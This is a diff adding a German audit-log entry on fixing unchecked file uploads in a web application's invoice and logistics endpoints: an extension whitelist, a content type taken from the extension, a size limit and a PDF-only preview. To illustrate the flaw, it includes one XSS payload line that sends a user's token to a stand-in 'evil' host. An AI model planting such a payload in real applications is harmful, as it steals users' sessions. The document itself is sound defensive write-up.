@@ -3379,3 +3379,63 @@ A/B-Lauf über die gesamte Suite, beide Stände auf frischen Datenbanken:
 **178 failed / 762 passed / 31 errors — identisch**, null Unterschiede in
 beide Richtungen. Die Vorschau-Endpunkte der Mails laufen in dieser Suite mit
 und decken das Escaping ab.
+
+---
+
+### Datei-Uploads geprüft (Audit-Befund #8) – 2026-09-09
+
+**Problem.** Drei Endpunkte nahmen Dateien per Multipart entgegen und legten
+sie **ohne jede Prüfung** auf der Platte ab: Eingangsrechnungen
+(`routes/invoices.py`) sowie Frachtdokumente und Kunden-Lieferscheine
+(`routes/logistics.py`).
+
+- **Keine Endungsprüfung.** Die Endung auf der Platte kam aus dem Dateinamen
+  (`uuid + os.path.splitext(filename)[1]`) — eine `.html` wurde gespeichert
+  wie ein PDF.
+- **Keine Größenprüfung.** Caddy lässt 100 MB je Anfrage durch, beliebig oft.
+- **Der Inhaltstyp kam vom Client** (`file.content_type`) und landete so in der
+  Datenbank. Das Frontend baute daraus einen Blob und öffnete ihn — und
+  `blob:`-URLs laufen im **Origin der Anwendung**.
+
+Damit war das die Kette: Ein Mitarbeiter lädt `rechnung.html` mit Inhalt
+`<script>fetch('https://evil/?t='+localStorage.token)</script>` und Typ
+`text/html` hoch. Der nächste Kollege klickt auf „Ansehen" — und sein Token
+liegt beim Angreifer. Gültig 24 Stunden, nicht widerrufbar.
+
+**Fix.** Neues `utils/uploads.py`:
+
+| Helfer | wirkt |
+|---|---|
+| `safe_extension` | nur Endungen aus `UPLOAD_ALLOWED_EXTENSIONS`, Pfad aus dem Namen entfernt |
+| `content_type_for` | Typ **aus der Endung**, nie aus dem Request |
+| `check_size` | 25 MB Obergrenze |
+| `pruefe_upload` | beides zusammen, gibt `(endung, content_type)` |
+
+`UPLOAD_ALLOWED_EXTENSIONS` ist die Liste der Kundendateien **plus `.xml`** —
+eine Eingangsrechnung kann als E-Rechnung eintreffen. Die Kundendatei-Regel
+selbst bleibt unverändert, sie hat einen anderen Zweck.
+
+> **`text/html` steht bewusst in keiner Typtabelle.** Alles ohne Eintrag fällt
+> auf `application/octet-stream`, und das lädt der Browser herunter, statt es
+> darzustellen. Ein Test hält das fest.
+
+Im Frontend zeigt `IncomingInvoicesTab` nur noch **PDFs** in der Vorschau,
+alles andere wird heruntergeladen. Das ist die zweite Sperre: der Typ kommt
+inzwischen serverseitig aus der Endung, aber die Vorschau soll auch dann sicher
+sein, wenn dort später etwas anderes ankommt.
+
+**Betroffene Dateien:** `backend/utils/uploads.py` (neu),
+`backend/routes/invoices.py`, `backend/routes/logistics.py`,
+`backend/tests/test_upload_guard.py` (neu),
+`frontend/src/components/accounting/IncomingInvoicesTab.js`, `AUDIT.md`.
+
+**Verifikation.** `pytest tests/test_upload_guard.py` → **23 passed**. Geprüft
+sind die Helfer und der Endpunkt: ein Upload namens `rechnung.html` mit
+Skript-Inhalt wird mit 422 abgewiesen, eine zu große Datei mit 413 — beides
+**bevor** etwas auf die Platte geschrieben wird. Frontend `npx craco build`
+→ „Compiled successfully", `undefcheck` sauber. A/B-Lauf über die gesamte
+Suite: **178 failed / 762 passed / 31 errors — identisch**, null Unterschiede.
+
+> Beim ersten Lauf fiel `.xml` durch die Prüfung. Das war kein Testfehler,
+> sondern eine zu enge Liste: E-Rechnungen kommen als XML. Ergänzt statt den
+> Test angepasst.
